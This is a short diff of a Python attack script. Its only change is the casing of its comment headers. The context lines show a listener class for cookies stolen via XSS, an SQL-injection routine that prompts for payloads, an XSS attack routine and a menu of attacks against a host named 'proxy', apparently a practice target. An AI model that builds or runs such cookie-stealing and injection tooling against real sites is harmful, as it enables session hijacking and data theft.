@@ -7,7 +7,7 @@ from http.server import BaseHTTPRequestHandler, HTTPServer
 target = "http://proxy"
 cookie_received = None
 
-# === Stealing Cookies via XSS Listener ===
+# === Stealing cookies via XSS listener ===
 class StealHandler(BaseHTTPRequestHandler):
     def do_GET(self):
         global cookie_received
@@ -27,7 +27,7 @@ def run_listener():
     while cookie_received is None:
         server.handle_request()
 
-# === SQL Injection Attack ===
+# === SQL injection attack ===
 def sqli_attack():
     print("\n[*] SQL Injection Mode")
     username = input("Enter SQLi payload for username: ")
@@ -46,7 +46,7 @@ def sqli_attack():
     else:
         print("[-] SQL Injection failed.")
 
-# === XSS Attack ===
+# === XSS attack ===
 def xss_attack():
     global cookie_received
     cookie_received = None
@@ -73,7 +73,7 @@ def xss_attack():
     else:
         print("[⏰] Timeout — no cookie received.")
 
-# === Main Menu ===
+# === Main menu ===
 def menu():
     while True:
         print("\nWhat attack do you want to perform?")
